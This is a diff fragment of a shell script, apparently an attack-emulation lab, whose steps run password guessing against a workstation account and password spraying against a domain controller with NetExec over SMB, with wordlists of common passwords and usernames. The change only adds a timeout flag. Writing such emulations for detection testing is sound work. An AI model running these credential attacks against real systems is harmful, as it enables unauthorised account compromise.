@@ -21,13 +21,13 @@ a2() {
   step "2. Password guessing (T1110.001) -> WS01, account j.perera"
   printf '%s\n' Password1 Welcome1 'Summer2026!' 'Winter2026!' Admin123 Qwerty123 \
     Password123 Letmein1 'Colombo2026!' Company123 Changeme1 > passwords.txt
-  nxc smb "$WS" -u j.perera -p passwords.txt | tee bruteforce.txt
+  nxc smb "$WS" -u j.perera -p passwords.txt --timeout 15 | tee bruteforce.txt
 }
 
 a3() {
   step "3. Password spraying (T1110.003) -> DC01, password Spring2026!"
   printf '%s\n' administrator j.perera s.fernando a.kumar m.jayasinghe n.silva svc_sql backup it.admin > users.txt
-  nxc smb "$DC" -u users.txt -p 'Spring2026!' --continue-on-success | tee spray.txt
+  nxc smb "$DC" -u users.txt -p 'Spring2026!' --continue-on-success --timeout 15 | tee spray.txt
 }
 
 a4() {
